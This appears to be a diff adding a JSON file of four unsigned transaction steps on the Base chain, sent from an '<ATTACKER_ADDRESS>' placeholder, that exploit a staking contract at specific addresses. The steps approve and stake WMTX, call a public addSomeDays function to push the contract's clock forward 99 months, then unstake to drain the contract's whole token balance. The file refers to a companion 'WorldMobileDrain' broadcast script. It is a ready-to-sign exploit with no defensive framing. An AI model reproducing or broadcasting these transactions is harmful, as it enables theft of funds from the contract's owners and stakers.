@@ -1,0 +1,47 @@
+{
+ "chain_id": 8453,
+ "chain": "Base",
+ "note": "Unsigned reference steps for the 4-tx EOA path at pin 77432197. Prefer broadcast/script/WorldMobileDrain.s.sol which executes these same calls with preflight checks. Never store a private key in this file. Data for addSomeDays assumes fresh state currentBlock=1788178397 and startTime=1788220800; the script computes daysToAdd dynamically.",
+ "steps": [
+  {
+   "step": 1,
+   "description": "Approve WMTStakingContractTestnet to pull 10.784247 WMTX (6 decimals)",
+   "chainId": 8453,
+   "from": "<ATTACKER_ADDRESS>",
+   "to": "0x3e31966d4f81C72D2a55310A6365A56A4393E98D",
+   "value": "0x0",
+   "gas": "0x0d6d4",
+   "data": "0x095ea7b300000000000000000000000082cd8918aeb4fbcf859a0abf18d9384dd3eff4290000000000000000000000000000000000000000000000000000000000a48df7"
+  },
+  {
+   "step": 2,
+   "description": "stake(10,784,247): sets startTime to next simulated month boundary",
+   "chainId": 8453,
+   "from": "<ATTACKER_ADDRESS>",
+   "to": "0x82cD8918aeB4FbCF859A0aBF18D9384DD3EFF429",
+   "value": "0x0",
+   "gas": "0x0b000",
+   "data": "0xa694fc3a0000000000000000000000000000000000000000000000000000000000a48df7"
+  },
+  {
+   "step": 3,
+   "description": "addSomeDays(2971): advances mutable public clock so completeMonths=99 (stateful; compute dynamically from startTime)",
+   "chainId": 8453,
+   "from": "<ATTACKER_ADDRESS>",
+   "to": "0x82cD8918aeB4FbCF859A0aBF18D9384DD3EFF429",
+   "value": "0x0",
+   "gas": "0x0b000",
+   "data": "0x80766d6e0000000000000000000000000000000000000000000000000000000000000b9b"
+  },
+  {
+   "step": 4,
+   "description": "unstake(): transfers principal + 5,492,368 base units reward to caller; contract WMTX balance becomes 0",
+   "chainId": 8453,
+   "from": "<ATTACKER_ADDRESS>",
+   "to": "0x82cD8918aeB4FbCF859A0aBF18D9384DD3EFF429",
+   "value": "0x0",
+   "gas": "0x186a0",
+   "data": "0x2def6620"
+  }
+ ]
+}
